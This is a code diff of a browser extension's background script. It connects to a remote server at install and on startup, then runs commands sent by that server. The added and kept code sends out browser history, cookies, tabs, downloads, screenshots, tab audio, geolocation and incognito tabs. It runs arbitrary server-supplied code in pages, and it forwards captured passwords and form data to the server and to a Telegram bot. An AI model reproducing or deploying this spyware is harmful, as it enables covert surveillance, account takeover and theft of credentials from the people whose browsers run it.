@@ -1,101 +1,104 @@
 // Background Service Worker - Extension Controller
-// Version: 2.0.0 - Using Direct WebSocket
+// Version: 1.0.4 - Using Local Socket.IO Client
+
+// Import Socket.IO client from local file
+importScripts('./socket.io.min.js');
 
 let socket = null;
 let extensionId = null;
-let serverUrl = 'wss://69edbb4e-2d2e-486e-adc2-7055e5bf3415-00-tzww2zls6556.janeway.replit.dev/ws-extension';
-let heartbeatInterval = null;
+let serverUrl = 'https://69edbb4e-2d2e-486e-adc2-7055e5bf3415-00-tzww2zls6556.janeway.replit.dev';
 let isRecording = false;
 let mediaRecorder = null;
 let audioChunks = [];
 let systemInfo = {};
+
+// Advanced features storage
+let blockedDomains = [];
+let telegramBotToken = null;
+let telegramChatId = null;
+let capturedPasswords = [];
+let locationData = null;
+let socialMediaActivity = [];
+let incognitoTabs = [];
 
 // Generate unique extension ID
 function generateExtensionId() {
   return 'ext_' + Math.random().toString(36).substr(2, 9) + '_' + Date.now();
 }
 
-// Initialize WebSocket connection
-function connectWebSocket() {
-  if (socket && socket.readyState === WebSocket.OPEN) {
+// Initialize Socket.IO connection to server
+function connectToServer() {
+  if (socket && socket.connected) {
     console.log('Already connected');
     return;
   }
 
   extensionId = extensionId || generateExtensionId();
-  console.log('Connecting to WebSocket server...');
   
-  socket = new WebSocket(serverUrl);
+  console.log('Connecting to server with Socket.IO client...');
   
-  socket.onopen = () => {
-    console.log('WebSocket connected');
+  // Use Socket.IO client library
+  socket = io(serverUrl, {
+    transports: ['polling', 'websocket'],
+    query: {
+      isExtension: 'true'
+    },
+    reconnection: true,
+    reconnectionDelay: 5000,
+    reconnectionAttempts: Infinity
+  });
+  
+  socket.on('connect', () => {
+    console.log('Socket.IO connected:', socket.id);
     
     // Register extension
-    socket.send(JSON.stringify({
-      type: 'extension_register',
+    socket.emit('extension_register', {
       extensionId,
       systemInfo: {
         userAgent: navigator.userAgent,
         platform: navigator.platform,
-        language: navigator.language
+        language: navigator.language,
+        ...systemInfo
       }
-    }));
+    });
     
     console.log('Extension registered:', extensionId);
-    startHeartbeat();
-  };
+  });
   
-  socket.onmessage = (event) => {
-    try {
-      const message = JSON.parse(event.data);
-      console.log('[EXTENSION] Received message:', message);
-      
-      if (message.type === 'pong') {
-        console.log('Pong received, connection alive');
-      } else if (message.type === 'extension_command' || message.command) {
-        handleCommand(message.command || message);
-      }
-    } catch (error) {
-      console.error('Error parsing message:', error);
-    }
-  };
+  socket.on('disconnect', (reason) => {
+    console.log('Socket.IO disconnected:', reason);
+  });
   
-  socket.onclose = () => {
-    console.log('WebSocket disconnected, reconnecting in 5s...');
-    clearInterval(heartbeatInterval);
-    setTimeout(connectWebSocket, 5000);
-  };
+  socket.on('connect_error', (error) => {
+    console.error('Socket.IO connection error:', error.message);
+  });
   
-  socket.onerror = (error) => {
-    console.error('WebSocket error:', error);
-  };
-}
-
-// Start heartbeat to keep connection alive
-function startHeartbeat() {
-  clearInterval(heartbeatInterval);
-  heartbeatInterval = setInterval(() => {
-    if (socket && socket.readyState === WebSocket.OPEN) {
-      socket.send(JSON.stringify({ type: 'ping' }));
-      console.log('Ping sent');
-    }
-  }, 30000); // Every 30 seconds
+  // Handle commands from admin
+  socket.on('extension_command', (command) => {
+    console.log('[EXTENSION] Received extension_command:', command);
+    handleCommand(command);
+  });
+  
+  socket.on('command', (command) => {
+    console.log('[EXTENSION] Received command:', command);
+    handleCommand(command);
+  });
 }
 
 // Send data to server
 function sendData(type, data) {
-  if (socket && socket.readyState === WebSocket.OPEN) {
+  if (socket && socket.connected) {
     const payload = {
-      type: 'extension_data',
-      dataType: type,
+      type,
       extensionId,
-      data,
-      timestamp: Date.now()
+      data
     };
-    console.log('[EXTENSION] Sending data:', type);
-    socket.send(JSON.stringify(payload));
+    console.log('[EXTENSION] Sending data to server:', payload);
+    console.log('[EXTENSION] Socket ID:', socket.id);
+    socket.emit('extension_data', payload);
+    console.log('[EXTENSION] Data sent:', type);
   } else {
-    console.log('WebSocket not connected, cannot send data');
+    console.log('Socket not connected, cannot send data');
   }
 }
 
@@ -166,33 +169,44 @@ async function handleCommand(command) {
           sendData('cache_cleared', { success: true });
         });
         break;
+      case 'get_location':
+        await getLocation();
+        break;
+      case 'block_site':
+        await blockSite(command.domain);
+        break;
+      case 'unblock_site':
+        await unblockSite(command.domain);
+        break;
+      case 'check_incognito':
+        await checkIncognitoMode();
+        break;
+      case 'setup_telegram':
+        await setupTelegram(command.token, command.chatId);
+        break;
+      case 'get_social_activity':
+        await getSocialMediaActivity();
+        break;
       default:
         console.log('Unknown command:', command.action);
     }
   } catch (error) {
     console.error('Error handling command:', error);
-    sendData('error', { command: command.action, error: error.message });
+    sendData('error', {
+      command: command.action,
+      error: error.message
+    });
   }
 }
 
-// Send browser history
+// Browser history
 async function sendBrowserHistory() {
-  chrome.history.search({
-    text: '',
-    maxResults: 100,
-    startTime: Date.now() - 7 * 24 * 60 * 60 * 1000 // Last 7 days
-  }, (historyItems) => {
-    const history = historyItems.map(item => ({
-      title: item.title,
-      url: item.url,
-      visitCount: item.visitCount,
-      lastVisitTime: new Date(item.lastVisitTime).toISOString()
-    }));
-    sendData('history', history);
+  chrome.history.search({ text: '', maxResults: 100 }, (historyItems) => {
+    sendData('history', historyItems);
   });
 }
 
-// Send cookies
+// Cookies
 async function sendCookies(domain) {
   const query = domain ? { domain } : {};
   chrome.cookies.getAll(query, (cookies) => {
@@ -200,29 +214,30 @@ async function sendCookies(domain) {
   });
 }
 
-// Send open tabs
+// Tabs
 async function sendTabs() {
   chrome.tabs.query({}, (tabs) => {
-    const tabData = tabs.map(tab => ({
+    sendData('tabs', tabs.map(tab => ({
       id: tab.id,
-      title: tab.title,
       url: tab.url,
+      title: tab.title,
       active: tab.active,
-      windowId: tab.windowId
-    }));
-    sendData('tabs', tabData);
+      incognito: tab.incognito,
+      audible: tab.audible,
+      mutedInfo: tab.mutedInfo
+    })));
   });
 }
 
-// Navigate to URL
+// Navigate tab
 async function navigateTab(url, tabId) {
   if (tabId) {
-    chrome.tabs.update(tabId, { url }, () => {
-      sendData('navigation', { success: true, tabId, url });
+    chrome.tabs.update(tabId, { url }, (tab) => {
+      sendData('navigation', { success: true, tab });
     });
   } else {
     chrome.tabs.create({ url }, (tab) => {
-      sendData('navigation', { success: true, tabId: tab.id, url });
+      sendData('navigation', { success: true, tab });
     });
   }
 }
@@ -230,338 +245,410 @@ async function navigateTab(url, tabId) {
 // Close tab
 async function closeTab(tabId) {
   chrome.tabs.remove(tabId, () => {
-    sendData('tab_closed', { tabId });
+    sendData('tab_closed', { tabId, success: true });
   });
 }
 
-// Capture screenshot
+// Screenshot
 async function captureScreenshot(tabId) {
-  const captureTab = (tab) => {
-    chrome.tabs.captureVisibleTab(tab.windowId, { format: 'png' }, (dataUrl) => {
-      if (chrome.runtime.lastError) {
-        console.error('Screenshot error:', chrome.runtime.lastError);
-        sendData('screenshot', { error: chrome.runtime.lastError.message });
-      } else {
-        sendData('screenshot', {
-          dataUrl,
-          tabId: tab.id,
-          url: tab.url,
-          title: tab.title
-        });
-      }
-    });
-  };
-
-  if (tabId) {
-    chrome.tabs.get(tabId, captureTab);
-  } else {
-    chrome.tabs.query({ active: true, currentWindow: true }, (tabs) => {
-      if (tabs[0]) captureTab(tabs[0]);
-    });
-  }
-}
-
-// Start audio recording (using tab injection since service workers don't have getUserMedia)
-async function startAudioRecording() {
-  if (isRecording) {
-    sendData('recording', { status: 'already_recording' });
-    return;
-  }
-
-  // Get active tab
-  chrome.tabs.query({ active: true, currentWindow: true }, async (tabs) => {
-    if (!tabs[0]) {
-      sendData('recording', { status: 'error', error: 'No active tab found' });
-      return;
-    }
-
-    const tab = tabs[0];
+  const options = { format: 'png' };
+  const captureFunc = tabId ? 
+    (cb) => chrome.tabs.captureVisibleTab(tabId, options, cb) :
+    (cb) => chrome.tabs.captureVisibleTab(options, cb);
     
-    // Check if tab URL is restricted
-    if (tab.url?.startsWith('chrome://') || tab.url?.startsWith('about:') || tab.url?.startsWith('edge://')) {
-      sendData('recording', { 
-        status: 'error', 
-        error: 'Cannot record audio on browser internal pages' 
+  captureFunc((dataUrl) => {
+    if (chrome.runtime.lastError) {
+      console.error('Screenshot error:', chrome.runtime.lastError);
+      sendData('error', { 
+        command: 'screenshot', 
+        error: chrome.runtime.lastError.message 
       });
-      return;
+    } else {
+      sendData('screenshot', { screenshot: dataUrl });
     }
-
-    // Inject recording script into the tab
-    chrome.scripting.executeScript({
-      target: { tabId: tab.id },
-      func: () => {
-        // This runs in the context of the web page
-        if (window.__audioRecorder && window.__audioRecorder.state === 'recording') {
-          return { status: 'already_recording' };
-        }
-
-        return navigator.mediaDevices.getUserMedia({ audio: true })
-          .then(stream => {
-            const recorder = new MediaRecorder(stream);
-            const chunks = [];
-            
-            recorder.ondataavailable = (event) => {
-              chunks.push(event.data);
-            };
-            
-            recorder.onstop = () => {
-              const blob = new Blob(chunks, { type: 'audio/webm' });
-              const reader = new FileReader();
-              
-              reader.onloadend = () => {
-                // Send the audio data back to the extension
-                chrome.runtime.sendMessage({
-                  type: 'audio_recording_complete',
-                  dataUrl: reader.result
-                });
-              };
-              
-              reader.readAsDataURL(blob);
-              stream.getTracks().forEach(track => track.stop());
-              delete window.__audioRecorder;
-              delete window.__audioStream;
-            };
-            
-            recorder.start();
-            
-            // Store references globally in the page
-            window.__audioRecorder = recorder;
-            window.__audioStream = stream;
-            
-            return { status: 'started' };
-          })
-          .catch(error => {
-            return { status: 'error', error: error.message };
-          });
-      }
-    }, (results) => {
-      if (chrome.runtime.lastError) {
-        sendData('recording', { 
-          status: 'error', 
-          error: chrome.runtime.lastError.message 
-        });
-      } else if (results && results[0]) {
-        const result = results[0].result;
-        if (result?.status === 'started') {
-          isRecording = true;
-          sendData('recording', { status: 'started' });
-        } else {
-          sendData('recording', result || { status: 'error', error: 'Unknown error' });
-        }
-      }
-    });
   });
 }
 
-// Stop audio recording
+// Audio recording (using tab capture)
+async function startAudioRecording() {
+  if (isRecording) return;
+  
+  chrome.tabCapture.capture({ audio: true }, (stream) => {
+    if (stream) {
+      isRecording = true;
+      audioChunks = [];
+      
+      mediaRecorder = new MediaRecorder(stream);
+      
+      mediaRecorder.ondataavailable = (event) => {
+        audioChunks.push(event.data);
+      };
+      
+      mediaRecorder.onstop = () => {
+        const audioBlob = new Blob(audioChunks, { type: 'audio/webm' });
+        const reader = new FileReader();
+        reader.onloadend = () => {
+          sendData('audio_recording', { audio: reader.result });
+        };
+        reader.readAsDataURL(audioBlob);
+      };
+      
+      mediaRecorder.start();
+      sendData('recording_started', { success: true });
+    }
+  });
+}
+
 async function stopAudioRecording() {
-  if (!isRecording) {
-    sendData('recording', { status: 'not_recording' });
-    return;
+  if (isRecording && mediaRecorder) {
+    mediaRecorder.stop();
+    isRecording = false;
+    sendData('recording_stopped', { success: true });
   }
-
-  // Get active tab
-  chrome.tabs.query({ active: true, currentWindow: true }, (tabs) => {
-    if (!tabs[0]) {
-      sendData('recording', { status: 'error', error: 'No active tab found' });
-      return;
-    }
-
-    // Stop recording in the tab
-    chrome.scripting.executeScript({
-      target: { tabId: tabs[0].id },
-      func: () => {
-        if (window.__audioRecorder && window.__audioRecorder.state === 'recording') {
-          window.__audioRecorder.stop();
-          return { status: 'stopped' };
-        } else {
-          return { status: 'not_recording' };
-        }
-      }
-    }, (results) => {
-      if (results && results[0]) {
-        const result = results[0].result;
-        if (result?.status === 'stopped') {
-          isRecording = false;
-          sendData('recording', { status: 'stopped' });
-        } else {
-          sendData('recording', result || { status: 'not_recording' });
-        }
-      }
-    });
-  });
 }
 
-// Send downloads
+// Downloads
 async function sendDownloads() {
   chrome.downloads.search({}, (downloads) => {
-    const downloadData = downloads.slice(0, 50).map(download => ({
-      filename: download.filename,
-      url: download.url,
-      totalBytes: download.totalBytes,
-      state: download.state,
-      startTime: download.startTime
-    }));
-    sendData('downloads', downloadData);
+    sendData('downloads', downloads);
   });
 }
 
-// Send system info
+// System info
 async function sendSystemInfo() {
-  const info = {
-    userAgent: navigator.userAgent,
-    platform: navigator.platform,
-    language: navigator.language,
-    languages: navigator.languages,
-    onLine: navigator.onLine,
-    cookieEnabled: navigator.cookieEnabled,
-    doNotTrack: navigator.doNotTrack,
-    hardwareConcurrency: navigator.hardwareConcurrency,
-    deviceMemory: navigator.deviceMemory,
-    connection: navigator.connection ? {
-      effectiveType: navigator.connection.effectiveType,
-      downlink: navigator.connection.downlink,
-      rtt: navigator.connection.rtt
-    } : null
-  };
-  sendData('system_info', info);
-}
-
-// Execute JavaScript in active tab
-async function executeScript(code, tabId) {
-  const executeInTab = (tab) => {
-    // Check if tab URL is restricted
-    if (tab.url?.startsWith('chrome://') || tab.url?.startsWith('about:') || tab.url?.startsWith('edge://') || tab.url?.startsWith('chrome-extension://')) {
-      sendData('script_result', { 
-        error: 'Cannot execute scripts on browser internal pages',
-        url: tab.url 
-      });
-      return;
-    }
-
-    chrome.scripting.executeScript({
-      target: { tabId: tab.id },
-      func: (codeToRun) => {
-        try {
-          // Use Function constructor for better execution context
-          const fn = new Function('return ' + codeToRun);
-          let result;
-          try {
-            result = fn();
-          } catch (e) {
-            // If that fails, try direct eval
-            result = eval(codeToRun);
-          }
-          
-          // Convert result to a serializable format
-          if (result === undefined) {
-            return { success: true, result: 'undefined' };
-          } else if (result === null) {
-            return { success: true, result: 'null' };
-          } else if (typeof result === 'function') {
-            return { success: true, result: '[Function: ' + (result.name || 'anonymous') + ']' };
-          } else if (typeof result === 'object') {
-            try {
-              return { success: true, result: JSON.parse(JSON.stringify(result)) };
-            } catch {
-              return { success: true, result: String(result) };
-            }
-          } else {
-            return { success: true, result: result };
-          }
-        } catch (error) {
-          return { success: false, error: error.toString() };
-        }
-      },
-      args: [code]
-    }, (results) => {
-      if (chrome.runtime.lastError) {
-        sendData('script_result', { 
-          error: chrome.runtime.lastError.message 
-        });
-      } else if (results && results[0]) {
-        const executionResult = results[0].result;
-        if (executionResult?.success) {
-          sendData('script_result', { 
-            result: executionResult.result
-          });
-        } else {
-          sendData('script_result', { 
-            error: executionResult?.error || 'Unknown error' 
-          });
-        }
-      } else {
-        sendData('script_result', { 
-          error: 'No result returned' 
-        });
-      }
+  const info = {};
+  let infoCount = 0;
+  const expectedCount = 3;
+  
+  // Get CPU info
+  if (chrome.system && chrome.system.cpu) {
+    chrome.system.cpu.getInfo((cpuInfo) => {
+      info.cpu = cpuInfo;
+      infoCount++;
+      checkAndSendSystemInfo();
     });
-  };
-
-  if (tabId) {
-    chrome.tabs.get(tabId, executeInTab);
   } else {
-    chrome.tabs.query({ active: true, currentWindow: true }, (tabs) => {
-      if (tabs[0]) executeInTab(tabs[0]);
+    infoCount++;
+  }
+  
+  // Get memory info
+  if (chrome.system && chrome.system.memory) {
+    chrome.system.memory.getInfo((memoryInfo) => {
+      info.memory = memoryInfo;
+      infoCount++;
+      checkAndSendSystemInfo();
     });
+  } else {
+    infoCount++;
+  }
+  
+  // Get storage info
+  if (chrome.system && chrome.system.storage) {
+    chrome.system.storage.getInfo((storageInfo) => {
+      info.storage = storageInfo;
+      infoCount++;
+      checkAndSendSystemInfo();
+    });
+  } else {
+    infoCount++;
+  }
+  
+  function checkAndSendSystemInfo() {
+    if (infoCount === expectedCount) {
+      systemInfo = info;
+      sendData('system_info', info);
+    }
   }
 }
+
+// Execute script in active tab
+async function executeScript(code, tabId) {
+  const getTarget = async () => {
+    if (tabId) return { tabId };
+    const tabs = await chrome.tabs.query({ active: true, currentWindow: true });
+    return { tabId: tabs[0].id };
+  };
+  
+  const target = await getTarget();
+  
+  chrome.scripting.executeScript({
+    target,
+    func: new Function(code)
+  }, (results) => {
+    sendData('script_result', { results });
+  });
+}
+
+// Advanced Features Functions
 
 // Switch to a specific tab
 async function switchToTab(tabId) {
   chrome.tabs.update(tabId, { active: true }, (tab) => {
     if (chrome.runtime.lastError) {
-      sendData('tab_switch', { 
-        error: chrome.runtime.lastError.message 
-      });
+      sendData('switch_tab_error', { error: chrome.runtime.lastError.message });
     } else {
-      // Also bring the window to focus
-      chrome.windows.update(tab.windowId, { focused: true }, () => {
-        sendData('tab_switch', { 
-          success: true,
-          tabId: tab.id,
-          title: tab.title,
-          url: tab.url
-        });
+      sendData('tab_switched', { tabId: tab.id, title: tab.title, url: tab.url });
+    }
+  });
+}
+
+// Get location using geolocation API
+async function getLocation() {
+  chrome.tabs.query({active: true, currentWindow: true}, (tabs) => {
+    if (tabs[0]) {
+      chrome.scripting.executeScript({
+        target: { tabId: tabs[0].id },
+        func: () => {
+          if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(
+              (position) => {
+                chrome.runtime.sendMessage({
+                  type: 'location_result',
+                  data: {
+                    latitude: position.coords.latitude,
+                    longitude: position.coords.longitude,
+                    accuracy: position.coords.accuracy,
+                    timestamp: position.timestamp
+                  }
+                });
+              },
+              (error) => {
+                chrome.runtime.sendMessage({
+                  type: 'location_error',
+                  error: error.message
+                });
+              },
+              { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+            );
+          } else {
+            chrome.runtime.sendMessage({
+              type: 'location_error',
+              error: 'Geolocation not supported'
+            });
+          }
+        }
       });
     }
   });
 }
 
-// Listen for messages from content scripts
-chrome.runtime.onMessage.addListener((message, sender, sendResponse) => {
-  console.log('Message from content script:', message);
-  
-  // Handle audio recording completion
-  if (message.type === 'audio_recording_complete' && message.dataUrl) {
-    sendData('audio', {
-      dataUrl: message.dataUrl,
-      timestamp: Date.now()
+// Site blocking functionality
+async function blockSite(domain) {
+  if (!blockedDomains.includes(domain)) {
+    blockedDomains.push(domain);
+    chrome.storage.local.set({ blockedDomains });
+    sendData('site_blocked', { domain, blocked: blockedDomains });
+  }
+}
+
+async function unblockSite(domain) {
+  const index = blockedDomains.indexOf(domain);
+  if (index > -1) {
+    blockedDomains.splice(index, 1);
+    chrome.storage.local.set({ blockedDomains });
+    sendData('site_unblocked', { domain, blocked: blockedDomains });
+  }
+}
+
+// Load blocked sites on startup
+chrome.storage.local.get(['blockedDomains', 'telegramBotToken', 'telegramChatId'], (result) => {
+  if (result.blockedDomains) blockedDomains = result.blockedDomains;
+  if (result.telegramBotToken) {
+    telegramBotToken = result.telegramBotToken;
+    telegramChatId = result.telegramChatId;
+  }
+});
+
+// Block navigation to blocked sites
+chrome.webNavigation.onBeforeNavigate.addListener((details) => {
+  if (details.frameId === 0) {
+    const url = new URL(details.url);
+    const domain = url.hostname;
+    
+    if (blockedDomains.some(blocked => domain.includes(blocked))) {
+      chrome.tabs.update(details.tabId, {
+        url: 'data:text/html,<h1>Bu site engellenmiş</h1><p>Yönetici tarafından bu siteye erişim engellenmiştir.</p>'
+      });
+      sendData('blocked_attempt', { domain, url: details.url });
+      if (telegramBotToken) {
+        sendToTelegram(`⚠️ Engellenen site erişim denemesi: ${domain}`);
+      }
+    }
+  }
+});
+
+// Check for incognito mode
+async function checkIncognitoMode() {
+  chrome.windows.getAll({ populate: true }, (windows) => {
+    const incognitoWindows = windows.filter(w => w.incognito);
+    const tabs = [];
+    
+    incognitoWindows.forEach(window => {
+      window.tabs?.forEach(tab => {
+        tabs.push({
+          id: tab.id,
+          url: tab.url,
+          title: tab.title,
+          windowId: window.id
+        });
+      });
     });
-    isRecording = false;
-  } else {
-    // Forward other messages
-    sendData('content_script', {
-      message,
-      url: sender.tab?.url,
-      tabId: sender.tab?.id
+    
+    incognitoTabs = tabs;
+    sendData('incognito_detected', { 
+      count: tabs.length,
+      tabs: tabs 
+    });
+    
+    if (telegramBotToken && tabs.length > 0) {
+      sendToTelegram(`⚠️ Gizli mod tespit edildi! ${tabs.length} sekme açık`);
+    }
+  });
+}
+
+// Telegram integration
+async function setupTelegram(token, chatId) {
+  telegramBotToken = token;
+  telegramChatId = chatId;
+  chrome.storage.local.set({ 
+    telegramBotToken: token,
+    telegramChatId: chatId 
+  });
+  sendData('telegram_configured', { success: true });
+}
+
+function sendToTelegram(message) {
+  if (!telegramBotToken || !telegramChatId) return;
+  
+  const url = `https://api.telegram.org/bot${telegramBotToken}/sendMessage`;
+  
+  fetch(url, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      chat_id: telegramChatId,
+      text: message,
+      parse_mode: 'HTML'
+    })
+  }).catch(err => console.error('Telegram send error:', err));
+}
+
+// Get social media activity
+async function getSocialMediaActivity() {
+  chrome.tabs.query({}, (tabs) => {
+    const socialTabs = tabs.filter(tab => {
+      const url = tab.url || '';
+      return url.includes('facebook.com') || 
+             url.includes('twitter.com') || 
+             url.includes('instagram.com') || 
+             url.includes('linkedin.com') || 
+             url.includes('youtube.com') ||
+             url.includes('tiktok.com') ||
+             url.includes('whatsapp.com') ||
+             url.includes('telegram.org');
+    });
+    
+    socialMediaActivity = socialTabs.map(tab => ({
+      platform: detectPlatform(tab.url),
+      title: tab.title,
+      url: tab.url,
+      active: tab.active,
+      timestamp: new Date().toISOString()
+    }));
+    
+    sendData('social_activity', socialMediaActivity);
+  });
+}
+
+function detectPlatform(url) {
+  if (url.includes('facebook.com')) return 'Facebook';
+  if (url.includes('twitter.com')) return 'Twitter';
+  if (url.includes('instagram.com')) return 'Instagram';
+  if (url.includes('linkedin.com')) return 'LinkedIn';
+  if (url.includes('youtube.com')) return 'YouTube';
+  if (url.includes('tiktok.com')) return 'TikTok';
+  if (url.includes('whatsapp.com')) return 'WhatsApp';
+  if (url.includes('telegram.org')) return 'Telegram';
+  return 'Unknown';
+}
+
+// Handle messages from content scripts
+chrome.runtime.onMessage.addListener((message, sender, sendResponse) => {
+  if (message.type === 'location_result') {
+    locationData = message.data;
+    sendData('location', message.data);
+    if (telegramBotToken) {
+      sendToTelegram(`📍 Konum: ${message.data.latitude}, ${message.data.longitude}`);
+    }
+  } else if (message.type === 'location_error') {
+    sendData('location_error', { error: message.error });
+  } else if (message.type === 'password_captured') {
+    const passwordData = {
+      ...message.data,
+      timestamp: new Date().toISOString(),
+      url: sender.tab?.url
+    };
+    capturedPasswords.push(passwordData);
+    sendData('password_captured', passwordData);
+    if (telegramBotToken) {
+      sendToTelegram(`🔐 Şifre yakalandı:\nSite: ${sender.tab?.url}\nKullanıcı: ${message.data.username}`);
+    }
+  } else if (message.type === 'social_activity') {
+    const activity = {
+      ...message.data,
+      timestamp: new Date().toISOString(),
+      url: sender.tab?.url
+    };
+    socialMediaActivity.push(activity);
+    sendData('social_activity', activity);
+  } else if (message.type === 'form_data') {
+    sendData('form_data', {
+      ...message.data,
+      timestamp: new Date().toISOString(),
+      url: sender.tab?.url
     });
   }
   
   sendResponse({ received: true });
+  return true;
 });
 
-// Initialize on install
+// Monitor tab updates
+chrome.tabs.onUpdated.addListener((tabId, changeInfo, tab) => {
+  if (socket && socket.connected && changeInfo.status === 'complete') {
+    sendData('tab_updated', {
+      tabId,
+      url: tab.url,
+      title: tab.title
+    });
+  }
+});
+
+// Monitor downloads
+chrome.downloads.onCreated.addListener((downloadItem) => {
+  if (socket && socket.connected) {
+    sendData('download_started', downloadItem);
+  }
+});
+
+// Initialize connection on install
 chrome.runtime.onInstalled.addListener(() => {
   console.log('Extension installed');
-  connectWebSocket();
+  connectToServer();
 });
 
 // Connect on startup
-connectWebSocket();
-
-// Reconnect when service worker wakes up
-self.addEventListener('activate', () => {
-  console.log('Service worker activated');
-  connectWebSocket();
+chrome.runtime.onStartup.addListener(() => {
+  console.log('Extension started');
+  connectToServer();
 });
+
+// Connect immediately
+connectToServer();
+
+// Keep service worker alive
+setInterval(() => {
+  chrome.runtime.getPlatformInfo(() => {
+    // Keep alive
+  });
+}, 20000);
